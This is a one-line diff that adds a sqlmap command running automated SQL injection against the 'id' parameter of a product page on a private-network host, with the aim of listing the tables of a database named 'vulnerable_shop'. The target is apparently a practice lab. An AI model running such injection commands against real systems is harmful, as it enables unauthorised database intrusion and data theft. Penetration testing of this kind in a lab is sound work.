@@ -1,0 +1,1 @@
+sqlmap -u "http://192.168.1.15:8000/product_detail.php?id=1" -p id --batch -D vulnerable_shop --tables
